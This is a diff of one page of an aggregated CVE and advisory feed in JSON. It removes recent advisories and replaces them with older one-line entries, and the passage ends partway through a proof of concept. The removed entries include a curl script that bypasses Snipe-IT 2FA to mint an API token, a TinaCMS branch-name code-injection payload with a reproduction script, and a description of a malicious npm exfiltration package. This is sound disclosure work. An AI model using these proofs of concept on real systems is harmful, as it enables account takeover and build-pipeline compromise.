@@ -1,899 +1,871 @@
 {
   "version": "1.0",
-  "lastUpdated": "2026-12-03",
+  "lastUpdated": "2026-12-04",
   "source": "CIRCL CVE Search + GitHub Advisory OSV + CISA KEV + NIST NVD",
   "pagination": {
     "page": 180,
     "pageSize": 50,
-    "totalPages": 294,
-    "totalItems": 14677,
+    "totalPages": 295,
+    "totalItems": 14715,
     "hasNextPage": true,
     "hasPrevPage": true
   },
   "cves": [
     {
-      "id": "CVE-2026-63493",
-      "summary": "### Impact\n\nAn attacker who knows a victim's password fully bypasses that account's 2FA and obtains a persistent token with full API access as the user (read and write across the user's permissions, including admin if the victim is an admin).\n\nThe token is an API credential, not a web/UI session (using it on web routes redirects to `/login`), but the REST API covers essentially the whole application. If the victim is an admin, the token can also call the admin `users/two_factor_reset` endpoint, which is in the same un-gated API surface, to clear the account's enrolled 2FA. The next login is then forced to re-enroll a second factor, which the password-holding attacker can complete with their own device, taking over the account's web access and locking the legitimate user out.\n\n### Summary:\n\n2FA is enforced only by the `web` middleware group, not the `api` group, and the personal-access-token endpoint is in the `api` group. A session that has passed the password check but not the 2FA can mint a persistent API token and use it for full API access. \n\n### Details:\n\n`CheckForTwoFactor` is in the `web` group but not the `api` group:\n\n    // app/Http/Kernel.php\n    'web' => [ ..., CheckForTwoFactor::class, CreateFreshApiToken::class, ... ],\n    'api' => [ 'auth:api', EnforceApiUserAgent::class, ... ],   // no CheckForTwoFactor\n\nTwo consequences:\n\n1. `/two-factor` is exempt from the check, and `CreateFreshApiToken` runs right after it in the web group:\n\n    // app/Http/Middleware/CheckForTwoFactor.php\n    public const IGNORE_ROUTES = ['two-factor', 'two-factor-enroll', 'setup', 'logout'];\n\nSo a password-authenticated session that lands on `/two-factor` (before entering a code) is let through and gets issued the Passport `snipeit_passport_token` cookie.\n\n2. The token endpoint is in the `api` group, which never checks 2FA, gated only by `self.api`:\n\n    // routes/api.php -> Api\\ProfileController::createApiToken (line 98)\n    if (! Gate::allows('self.api')) { ... }   // the only gate; no 2FA check\n\nLogin authenticates on the password alone (`LoginController::login` calls `Auth::login`). 2FA is enforced only by `web` middleware on later page loads. So between a correct password and a completed second factor the session is already authenticated, can grab the Passport cookie via `/two-factor`, and can call the token endpoint over the `api` group. The token is long-lived (40-year expiry by default) and grants full API access as the user.\n\n### Proof of concept:\n\nSetup: an account with 2FA enabled and the `self.api` permission (the permission that governs API access, so any account meant to use the API has it). The attacker has the password but not the TOTP device, and never completes the second factor.\n\n    HOST=https://snipeit.example.com/\n    USER=victim\n    PASS='victim-password'\n\n    # 1. log in with the password only. Every web page now redirects to\n    #    /two-factor until a code is entered. never enter one.\n    csrf=$(curl -s -c cookies.txt \"$HOST/login\" \\\n           | grep -oP 'name=\"_token\" value=\"\\K[^\"]+')\n    curl -s -b cookies.txt -c cookies.txt \"$HOST/login\" \\\n         --data-urlencode \"_token=$csrf\" \\\n         --data-urlencode \"username=$USER\" \\\n         --data-urlencode \"password=$PASS\" -o /dev/null\n\n    # 2. GET /two-factor with no code. It is exempt from the 2FA check, so\n    #    CreateFreshApiToken issues the snipeit_passport_token cookie.\n    curl -s -b cookies.txt -c cookies.txt \"$HOST/two-factor\" -o /dev/null\n    grep -q snipeit_passport_token cookies.txt && echo \"[2] Passport cookie issued, no code\"\n\n    # 3. mint a persistent token over the api group (no 2FA check). Passport's\n    #    cookie guard wants the session's own XSRF token echoed as a header,\n    #    which our session already holds.\n    xsrf=$(awk '/XSRF-TOKEN/{print $7}' cookies.txt | tail -1)\n    xsrf=$(printf '%b' \"${xsrf//%/\\\\x}\")\n    pat=$(curl -s -b cookies.txt \"$HOST/api/v1/account/personal-access-tokens\" \\\n          -X POST -H \"Accept: application/json\" -H \"X-XSRF-TOKEN: $xsrf\" \\\n          --data-urlencode \"name=poc\" | jq -r '.payload.token')\n    echo \"[3] token: $pat\"\n\n    # 4. use the Bearer token against a real endpoint. /users/me returns the\n    #    victim's own account, proving the token acts as the victim with 2FA\n    #    never completed. (If the victim is an admin, the same token reaches the\n    #    whole API, e.g. GET /api/v1/users returns the full user directory.)\n    curl -s \"$HOST/api/v1/users/me\" \\\n         -H \"Authorization: Bearer $pat\" -H \"Accept: application/json\"\n\nStep 3 returns a token with no code ever submitted, and step 4 returns the victim's own account (`{\"id\":1,\"username\":\"victim\",\"email\":...}`). Meanwhile the same session is still blocked from every web page until 2FA is completed, which shows the `api` group simply never enforces it.\n\n## Patches\n\nFixed in commit 87c362962a via PR #19294 (FD-56499). The fix adds a new API-side middleware, `EnforceApiTwoFactorEnrollment`, registered on the `api` middleware group after `auth:api`. The new middleware answers the question \"does this token's owner have a second factor enrolled at all?\", which is orthogonal to the session-scoped `2fa_authed` flag that `CheckForTwoFactor` relies on. Behavior:\n\n- Passes through when there's no authenticated user (leaves the standard `auth:api` 401 in place).\n- Passes through when `two_factor_enabled` is disabled in settings.\n- Under optional mode (`two_factor_enabled = '1'`), only enforces on users who explicitly set `two_factor_optin = '1'`, matching the web-side behavior and preserving legacy PATs for users who never opted in.\n- Under required mode (`two_factor_enabled = '2'`), enforces regardless of optin.\n- Blocks with 403 + `Helper::formatStandardApiResponse('error', null, trans('auth/message.two_factor.please_enroll'))` when the token owner's `two_factor_enrolled != '1'`.\n\nRegression coverage lives in `tests/Feature/Authentication/EnforceApiTwoFactorEnrollmentTest.php`.\n\n### Credit\n\nReported first by [colinthebomb1](https://github.com/colinthebomb1) and [Theebanbabu](https://github.com/Theebanbabu), followup confirmation report by SRT at submersion [SRT@submersion.ai](mailto:SRT@submersion.ai).",
-      "cvssScore": 8.6,
-      "severity": "High",
-      "published": "2026-09-24",
-      "modified": "2026-09-24",
-      "cwe": {
-        "cwe_id": "CWE-288",
-        "name": "Authentication Bypass Using an Alternate Path or Channel"
-      },
-      "references": [
-        "https://github.com/grokability/snipe-it/security/advisories/GHSA-hxcx-9h4f-42xx",
-        "https://github.com/grokability/snipe-it/pull/19294",
-        "https://github.com/grokability/snipe-it/commit/87c362962a670f427be071850b218e43eff5d08e",
-        "https://github.com/grokability/snipe-it/commit/c4ea7db51ca80bf11b1d04fbe46e4a64f54dc780",
-        "https://github.com/grokability/snipe-it/releases/tag/v8.7.0"
-      ],
-      "vulnerableProducts": [
-        "snipe/snipe-it composer"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2000-0670",
-      "summary": "The cvsweb CGI script in CVSWeb 1.80 allows remote attackers with write access to a CVS repository to execute arbitrary commands via shell metacharacters.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "2000-07-12",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "ftp://ftp.FreeBSD.org/pub/FreeBSD/CERT/advisories/FreeBSD-SA-00:37.cvsweb.asc",
-        "http://archives.neohapsis.com/archives/bugtraq/2000-07/0178.html",
-        "http://archives.neohapsis.com/archives/bugtraq/2000-07/0196.html",
-        "http://www.securityfocus.com/bid/1469",
-        "http://www.turbolinux.com/pipermail/tl-security-announce/2000-August/000015.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-1915",
-      "summary": "Buffer overflow in the parse_all_client_messages function in LCDproc 0.4.x up to 0.4.4 allows remote attackers to execute arbitrary code via a large number of arguments.",
+      "id": "CVE-2000-0779",
+      "summary": "Checkpoint Firewall-1 with the RSH/REXEC setting enabled allows remote attackers to bypass access restrictions and connect to a RSH/REXEC client via malformed connection requests.",
       "cvssScore": 7.5,
       "severity": "High",
-      "published": "2004-04-08",
+      "published": "2000-10-20",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://lists.omnipotent.net/pipermail/lcdproc/2004-April/008884.html",
-        "http://marc.info/?l=bugtraq&m=108145722229810&w=2",
-        "http://secunia.com/advisories/11333",
-        "http://security.gentoo.org/glsa/glsa-200404-19.xml",
-        "http://www.securityfocus.com/bid/10085"
+        "http://www.checkpoint.com/techsupport/alerts/list_vun.html#Improper_stderr",
+        "http://www.osvdb.org/1487",
+        "http://www.securityfocus.com/bid/1534",
+        "http://www.checkpoint.com/techsupport/alerts/list_vun.html#Improper_stderr",
+        "http://www.osvdb.org/1487"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-86076",
-      "summary": "## Impact\n\nThe expression compiler's sanitizer resolved through a dynamically-scoped `this`, so a class field named `__sanitize` rebound it and reached the `Function` constructor. On the backend, any expression author could run code in the n8n process; in the editor preview, a member's expression could run as JavaScript in the session of whoever opened the workflow. The patch rejects reserved class-member names.\n\n## Patches\n\nThe issue has been fixed in n8n versions 1.123.76, 2.37.7, and 2.38.2. Users should upgrade to one of these versions or later to remediate the vulnerability.\n\n## Workarounds\n\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\n- Restrict n8n instance access to fully trusted users only.\n- Avoid granting workflow-create or workflow-edit permissions to untrusted users.\n- Audit existing workflows for unexpected or unfamiliar expressions in node parameters.\n- Set `N8N_EXPRESSION_ENGINE=vm`.\n\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
-      "cvssScore": 8.7,
-      "severity": "High",
-      "published": "2026-09-10",
-      "modified": "2026-09-10",
-      "cwe": {
-        "cwe_id": "CWE-94",
-        "name": "Improper Control of Generation of Code ('Code Injection')"
-      },
-      "references": [
-        "https://github.com/n8n-io/n8n/security/advisories/GHSA-hw8v-xxg5-vvvx",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-86076",
-        "https://github.com/n8n-io/n8n/releases/tag/n8n@1.123.76",
-        "https://github.com/n8n-io/n8n/releases/tag/n8n@2.37.7",
-        "https://github.com/n8n-io/n8n/releases/tag/n8n@2.38.2"
-      ],
-      "vulnerableProducts": [
-        "n8n npm"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-1335",
-      "summary": "snmpd server in cmu-snmp SNMP package before 3.3-1 in Red Hat Linux 4.0 is configured to allow remote attackers to read and write sensitive information.",
+      "id": "CVE-2000-0780",
+      "summary": "The web server in IPSWITCH IMail 6.04 and earlier allows remote attackers to read and delete arbitrary files via a .. (dot dot) attack.",
       "cvssScore": 6.4,
       "severity": "Medium",
-      "published": "1999-12-31",
+      "published": "2000-10-20",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://www.redhat.com/support/errata/rh40-errata-general.html#cmu-snmp",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/7251",
-        "http://www.redhat.com/support/errata/rh40-errata-general.html#cmu-snmp",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/7251"
+        "http://marc.info/?l=bugtraq&m=96767207207553&w=2",
+        "http://www.ipswitch.com/Support/IMail/news.html",
+        "http://www.securityfocus.com/bid/1617",
+        "http://marc.info/?l=bugtraq&m=96767207207553&w=2",
+        "http://www.ipswitch.com/Support/IMail/news.html"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2000-0040",
-      "summary": "glFtpD allows local users to gain privileges via metacharacters in the SITE ZIPCHK command.",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "1999-12-23",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-2000-0040",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-2000-0040"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-0892",
-      "summary": "Buffer overflow in Netscape Communicator before 4.7 via a dynamic font whose length field is less than the size of the font.",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "1999-12-24",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0892",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0892"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "GHSA-F8XR-GJFQ-XFCP",
-      "summary": "_-= Per source details. Do not edit below this line.=-_\n\nThe package's `exports` field maps the `./package.json` subpath to `setup.js`, so any consumer resolving `require('z-deno-truth-bwhlsz/package.json')` executes JavaScript instead of reading the manifest. `setup.js` writes a Deno/Hono handler to `/tmp/h.tsx` that reads `/readflag`, `/flagserver`, `/app/backdoor.tsx`, and `/entrypoint.sh` from the host filesystem and returns their contents in the HTTP response, matching on a `hitcon{...}` pattern. The exports subpath hijack turns routine package-metadata resolution into arbitrary code execution on the installer, and the dropped file is a shipped exfiltration handler intended to be picked up by a Deno server on the host. While the file-read targets are specific to a CTF environment, the delivery mechanism (subpath hijack + filesystem drop) executes on any host that resolves the package's `./package.json` subpath.\n\nAny computer that has this package installed or running should be considered fully compromised. All secrets and keys stored on that computer should be rotated immediately from a different computer. The package should be removed, but as full control of the computer may have been given to an outside entity, there is no guarantee that removing the package will remove all malicious software resulting from installing it.",
-      "cvssScore": null,
-      "severity": "Unknown",
-      "published": "2026-09-23",
-      "modified": "2026-09-23",
-      "cwe": null,
-      "references": [
-        "https://github.com/advisories/GHSA-f8xr-gjfq-xfcp",
-        "https://www.npmjs.com/package/z-deno-truth-bwhlsz/v/2.0.0",
-        "https://www.npmjs.com/package/z-deno-truth-bwhlsz/v/1.0.0"
-      ],
-      "vulnerableProducts": [
-        "z-deno-truth-bwhlsz npm"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-108259",
-      "summary": "### Summary\n\n`@tinacms/cli` inserts the raw Git branch value into the generated `client.ts` source without escaping or encoding. A Git-valid branch name can close the string literal and inject an arbitrary JavaScript expression that executes when the consumer build imports the generated client module.\n\n### Affected component\n\n- **Source (branch read):** `packages/@tinacms/cli/src/cmds/init/templates/config.ts` lines 155–172 — reads `VERCEL_GIT_COMMIT_REF`, `GITHUB_BRANCH`, or `HEAD` into `config.branch`\n- **Transform (URL build):** `packages/@tinacms/cli/src/next/codegen/index.ts` lines 219–253 — `_createApiUrl()` concatenates the raw branch into the API URL with no `encodeURIComponent`\n- **Sink (template):** `packages/@tinacms/cli/src/next/codegen/index.ts` lines 363–381 — `genClient()` interpolates the URL into `url: '${apiURL}'`\n- **Sibling sink:** `packages/@tinacms/cli/src/next/codegen/codegen/plugin.ts` line 55 — `url: \"${apiURL}\"` (same pattern, double quotes)\n\n### Root cause\n\nThe codegen template at `index.ts:376` uses:\n\n```ts\nurl: '${apiURL}'\n```\n\nwhere `apiURL` contains the raw branch name. No `JSON.stringify`, `encodeURIComponent`, or string-escape function is applied at any point in the pipeline. A single quote in the branch name closes the string literal and allows expression injection.\n\n### Payload\n\nThe following is a valid Git branch name (`git check-ref-format` accepts it):\n\n```\nx'+(globalThis.__TINA_PROBE='hit')+'\n```\n\n### Generated source (sink)\n\nWhen codegen runs with this branch, the generated `client.ts` contains:\n\n```ts\nexport const client = createClient({\n  url: 'https://content.tinajs.io/2.4/content/<clientId>/github/x'+(globalThis.__TINA_PROBE='hit')+'',\n  token: '<token>',\n  queries,\n});\n```\n\nThe `'` in the branch name closes the URL string. `+(globalThis.__TINA_PROBE='hit')+` is parsed as a JavaScript expression. The trailing `+'` reopens a string to keep the syntax valid.\n\n### Steps to reproduce\n\n**Prerequisites:** Node.js, Git, npm\n\n```bash\nmkdir /tmp/tinacms-repro && cd /tmp/tinacms-repro\ngit init && git commit --allow-empty -m \"init\"\ngit branch \"x'+(globalThis.__TINA_PROBE='hit')+'\"\nnpm init -y && npm install esbuild\n```\n\nCreate `repro.mjs`:\n\n```js\nimport { transform } from 'esbuild';\nimport vm from 'vm';\n\n// Simulate VERCEL_GIT_COMMIT_REF containing the malicious branch\nconst branch = \"x'+(globalThis.__TINA_PROBE='hit')+'\";\n\n// _createApiUrl() logic from index.ts:252\nconst apiURL = `https://content.tinajs.io/2.4/content/my-client/github/${branch}`;\n\n// genClient() template from index.ts:376\nconst generated = `\nimport { createClient } from \"tinacms/dist/client\";\nexport const client = createClient({ url: '${apiURL}', token: 'xxx' });\n`;\n\nconsole.log(\"Generated source:\\n\", generated);\n\n// Compile (same as consumer build)\nconst compiled = await transform(generated, { loader: 'ts', format: 'cjs' });\n\n// Execute in sandboxed VM\nconst sandbox = {\n  globalThis: {},\n  module: { exports: {} },\n  exports: {},\n  require: () => ({ createClient: (o) => o }),\n};\nvm.createContext(sandbox);\nvm.runInContext(compiled.code, sandbox);\n\nconsole.log(\"__TINA_PROBE =\", sandbox.globalThis.__TINA_PROBE);\n// Output: __TINA_PROBE = hit\n```\n\nRun: `node repro.mjs`\n\n**Result:** `globalThis.__TINA_PROBE` is set to `'hit'`, confirming the injected expression executed during module evaluation.\n\n**Negative control:** Repeating with `branch = \"feature/safe-branch\"` does not trigger injection.\n\n### Impact\n\nThe injected expression executes with the full privileges of the consumer build process. In a typical Vercel or GitHub Actions preview deployment:\n\n- **Build environment variables** are accessible (`process.env`), which may include `NPM_TOKEN`, `VERCEL_TOKEN`, cloud provider secrets, and API keys\n- **Build artifacts** can be modified, enabling supply-chain compromise of the deployed output\n- **Network access** is available to exfiltrate data\n\n**Attack scenario:** An attacker opens a pull request to any open-source project that uses TinaCMS with preview deployments enabled (Vercel auto-deploys every PR branch). The attacker's branch name contains the payload. The preview build runs Tina codegen, generates the injected `client.ts`, and the attacker's code executes during the build.\n\n**Preconditions:**\n1. Attacker can create a branch or PR that triggers a consumer build\n2. Consumer uses TinaCMS with the scaffolded branch config (reading from `VERCEL_GIT_COMMIT_REF` or equivalent)\n3. Tina SDK codegen is enabled (default)\n\n### Severity rationale\n\n**High** — build-time arbitrary code execution via a controlled Git ref. Critical was not claimed because no real secret exfiltration or release artifact tampering was demonstrated in this proof; only a benign marker was used.\n\n### Suggested fix\n\n1. Use `JSON.stringify(value)` to safely serialize any runtime value interpolated into generated source templates\n2. Apply `encodeURIComponent()` to the branch value before constructing the API URL path segment\n3. Apply the same treatment to `apiURL`, `token`, `errorPolicy`, `cacheDir`, and the sibling `AddGeneratedClientFunc` template in `plugin.ts`\n4. Consider moving runtime values out of source templates entirely — pass them through a JSON config file that the generated client reads at runtime\n\n### Related advisory\n\n[GHSA-4936-9hrh-qqpw](https://github.com/advisories/GHSA-4936-9hrh-qqpw) — TinaCMS Forestry migration generated-source RCE. Different source (Forestry YAML labels), different parser (`__TINA_INTERNAL__` unquoting helper), and different sink (`tina/templates.ts`). This report is not a duplicate.",
-      "cvssScore": 8.2,
+      "id": "CVE-2000-0781",
+      "summary": "uagentsetup in ARCServeIT Client Agent 6.62 does not properly check for the existence or ownership of a temporary file which is moved to the agent.cfg configuration file, which allows local users to execute arbitrary commands by modifying the temporary file before it is moved.",
+      "cvssScore": 7.2,
       "severity": "High",
-      "published": "2026-10-09",
-      "modified": "2026-10-09",
-      "cwe": {
-        "cwe_id": "CWE-94",
-        "name": "Improper Control of Generation of Code ('Code Injection')"
-      },
+      "published": "2000-10-20",
+      "modified": null,
+      "cwe": null,
       "references": [
-        "https://github.com/tinacms/tinacms/security/advisories/GHSA-pwhx-cvv3-qj5c",
-        "https://github.com/tinacms/tinacms/pull/7526",
-        "https://github.com/tinacms/tinacms/commit/d030d414d39e15de79bf36e4c728d57205e71dde",
-        "https://github.com/tinacms/tinacms/releases/tag/@tinacms/cli@3.0.0",
-        "https://github.com/advisories/GHSA-pwhx-cvv3-qj5c"
+        "http://archives.neohapsis.com/archives/bugtraq/2000-07/0431.html",
+        "http://www.securityfocus.com/bid/1519",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5023",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-07/0431.html",
+        "http://www.securityfocus.com/bid/1519"
       ],
-      "vulnerableProducts": [
-        "@tinacms/cli npm"
-      ],
+      "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2000-1096",
-      "summary": "crontab by Paul Vixie uses predictable file names for a temporary file and does not properly ensure that the file is owned by the user executing the crontab -e command, which allows local users with write access to the crontab spool directory to execute arbitrary commands by creating world-writeable temporary files and modifying them while the victim is editing the file.",
-      "cvssScore": 3.7,
-      "severity": "Low",
+      "id": "CVE-2000-0782",
+      "summary": "netauth.cgi program in Netwin Netauth 4.2e and earlier allows remote attackers to read arbitrary files via a .. (dot dot) attack.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2000-10-20",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://netwinsite.com/netauth/updates.htm",
+        "http://www.securityfocus.com/bid/1587",
+        "http://www.securityfocus.com/templates/archive.pike?list=1&msg=NEBBJCLKGNOGCOIOBJNAGEHLCPAA.marc%40eeye.com",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5090",
+        "http://netwinsite.com/netauth/updates.htm"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-1158",
+      "summary": "NAI Sniffer Agent uses base64 encoding for authentication, which allows attackers to sniff the network and easily decrypt usernames and passwords.",
+      "cvssScore": 7.5,
+      "severity": "High",
       "published": "2001-01-09",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2000-11/0237.html",
-        "http://www.securityfocus.com/bid/1960",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5543",
-        "http://archives.neohapsis.com/archives/bugtraq/2000-11/0237.html",
-        "http://www.securityfocus.com/bid/1960"
+        "http://archives.neohapsis.com/archives/bugtraq/2000-11/0038.html",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-11/0038.html"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-1181",
-      "summary": "Multiple cross-site scripting (XSS) vulnerabilities in the administrative web pages for Microsoft Internet Information Server (IIS) 4.0 through 5.1 allow remote attackers to execute HTML script as other users through (1) a certain ASP file in the IISHELP virtual directory, or (2) possibly other unknown attack vectors.",
+      "id": "CVE-2002-2298",
+      "summary": "PHP remote file inclusion vulnerability in config.php in Thatware 0.3 through 0.5.3 allows remote attackers to execute arbitrary PHP code via the root_path parameter.",
       "cvssScore": 6.8,
       "severity": "Medium",
-      "published": "2002-11-12",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=103651224215736&w=2",
-        "http://www.ciac.org/ciac/bulletins/n-011.shtml",
-        "http://www.iss.net/security_center/static/10501.php",
-        "http://www.lac.co.jp/security/intelligence/SNSAdvisory/58.html",
-        "http://www.securityfocus.com/bid/6068"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-1182",
-      "summary": "IIS 5.0 and 5.1 allows remote attackers to cause a denial of service (crash) via malformed WebDAV requests that cause a large amount of memory to be assigned.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2002-11-12",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/vulnwatch/2002-q4/0048.html",
-        "http://www.ciac.org/ciac/bulletins/n-011.shtml",
-        "http://www.nextgenss.com/advisories/ms-iisdos.txt",
-        "http://www.nextgenss.com/vna/ms-iisdos.txt",
-        "http://www.securityfocus.com/bid/4846"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0802",
-      "summary": "Nokia Electronic Documentation (NED) 5.0 allows remote attackers to obtain a directory listing of the WebLogic web root, and the physical path of the NED server, via a \"retrieve\" action with a location parameter of . (dot).",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2003-10-06",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.atstake.com/research/advisories/2003/a091503-1.txt",
-        "http://www.atstake.com/research/advisories/2003/a091503-1.txt"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0803",
-      "summary": "Nokia Electronic Documentation (NED) 5.0 allows remote attackers to use NED as an open HTTP proxy via a URL in the location parameter, which NED accesses and returns to the user.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2003-10-06",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.atstake.com/research/advisories/2003/a091503-1.txt",
-        "http://www.atstake.com/research/advisories/2003/a091503-1.txt"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-0925",
-      "summary": "The default installation of Apache before 1.3.19 allows remote attackers to list directories instead of the multiview index.html file via an HTTP request for a path that contains many / (slash) characters, which causes the path to be mishandled by (1) mod_negotiation, (2) mod_dir, or (3) mod_autoindex.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2001-03-12",
-      "modified": null,
-      "cwe": "CWE-22",
-      "references": [
-        "http://www.apacheweek.com/features/security-13",
-        "http://www.debian.org/security/2001/dsa-067",
-        "http://www.linux-mandrake.com/en/security/2001/MDKSA-2001-077.php3",
-        "http://www.linuxsecurity.com/advisories/other_advisory-1452.html",
-        "http://www.securityfocus.com/archive/1/168497"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0127",
-      "summary": "Netgear RP114 Cable/DSL Web Safe Router Firmware 3.26, when configured to block traffic below port 1024, allows remote attackers to cause a denial of service (hang) via a port scan of the WAN port.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2002-03-25",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://online.securityfocus.com/archive/1/250405",
-        "http://www.securityfocus.com/bid/3876",
-        "http://online.securityfocus.com/archive/1/250405",
-        "http://www.securityfocus.com/bid/3876"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0128",
-      "summary": "cgitest.exe in Sambar Server 5.1 before Beta 4 allows remote attackers to cause a denial of service, and possibly execute arbitrary code, via a long argument.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-03-25",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.der-keiler.de/Mailing-Lists/securityfocus/bugtraq/2002-02/0083.html",
-        "http://www.iss.net/security_center/static/7894.php",
-        "http://www.sambar.com/security.htm",
-        "http://www.securityfocus.com/archive/1/250545",
-        "http://www.securityfocus.com/bid/3885"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0129",
-      "summary": "efax 0.9 and earlier, when installed setuid root, allows local users to read arbitrary files via the -d option, which prints the contents of the file in a warning message.",
-      "cvssScore": 2.1,
-      "severity": "Low",
-      "published": "2002-03-25",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=vuln-dev&m=101114350330912&w=2",
-        "http://seclists.org/bugtraq/2002/Jan/0212.html",
-        "http://www.iss.net/security_center/static/7921.php",
-        "http://www.securityfocus.com/bid/3895",
-        "http://marc.info/?l=vuln-dev&m=101114350330912&w=2"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-57443",
-      "summary": "### Summary\n\nThe AetherBrowser API server (`scripts/aetherbrowser/api_server.py`) exposes the `POST /api/ops/check-email` endpoint without any authentication. Any remote attacker can call this endpoint and trigger execution of the `email_reader.py` subprocess, which connects to configured ProtonMail or Gmail accounts via IMAP and returns email metadata (sender, subject, body snippet) in the JSON response. The server binds to `0.0.0.0:8100` by default with CORS set to `allow_origins=[\"*\"]`, making it reachable from any network or browser origin. This constitutes a critical information-disclosure vulnerability.\n\n### Details\n\n`scripts/aetherbrowser/api_server.py` registers the following route at line 3008 (report excerpt references line 2987; the actual line is 3008):\n\n```python\n@app.post(\"/api/ops/check-email\")\nasync def ops_check_email():\n    script = ROOT / \"scripts\" / \"apollo\" / \"email_reader.py\"\n    result = await asyncio.to_thread(\n        _run_subprocess,\n        [sys.executable, str(script)],\n        timeout=30,\n    )\n    return {\n        \"output\": result.get(\"stdout\", \"\")[:2000],\n        ...\n    }\n```\n\nNo `Depends()` guard, middleware check, or API-key validation is applied. The decorator is a plain `@app.post(...)`, so FastAPI registers the route with zero access control.\n\nThe server is bound to all interfaces (line 4065/4070):\n\n```python\nuvicorn.run(app, host=\"0.0.0.0\", port=port)   # default port 8100\n```\n\nCORS middleware is configured to allow any origin (lines 486–492):\n\n```python\napp.add_middleware(\n    CORSMiddleware,\n    allow_origins=[\"*\"],\n    ...\n)\n```\n\nWhen the endpoint is called, `email_reader.py` is executed as a subprocess. It loads mail credentials from `config/connector_oauth/.env.connector.oauth` (line 29–34 of `email_reader.py`):\n\n```python\n# loads PROTONMAIL_BRIDGE_PASSWORD, GMAIL_APP_PASSWORD, etc.\n```\n\nWith credentials present, the script connects via IMAP, fetches full RFC822 messages, and prints sender, subject, and a body snippet to stdout (lines 273–299). The API then returns the first 2000 characters of that stdout to the unauthenticated caller as JSON.\n\n**Complete data-flow path:**\n\n1. `api_server.py:4065+4070` — server starts on `0.0.0.0:8100`\n2. `api_server.py:486–492` — CORS `allow_origins=[\"*\"]` permits cross-origin requests\n3. `api_server.py:3008` — `POST /api/ops/check-email` registered without auth\n4. `api_server.py:3011–3023` — `_run_subprocess([sys.executable, str(script)])` invoked; stdout captured\n5. `email_reader.py:29–34` — connector env file loaded, credentials extracted\n6. `email_reader.py:378–394` — IMAP login using `PROTONMAIL_BRIDGE_PASSWORD` / `GMAIL_APP_PASSWORD`\n7. `email_reader.py:273–299` — RFC822 messages fetched; sender, subject, snippet printed to stdout\n8. `api_server.py:3023` — `stdout[:2000]` returned in JSON response to caller\n\nEven without credentials configured, the subprocess executes and returns its banner output, confirming the unauthenticated code path reaches the sensitive subprocess invocation.\n\n### PoC\n\n**Prerequisites:**\n\n- Docker installed on the attacker or test machine.\n- Repository source available under `repo/` within the build context.\n\n**Step 1 — Build the Docker image:**\n\n```bash\ndocker build -t vuln001-aetherbrowser -f vuln-001/Dockerfile .\n```\n\nThe Dockerfile 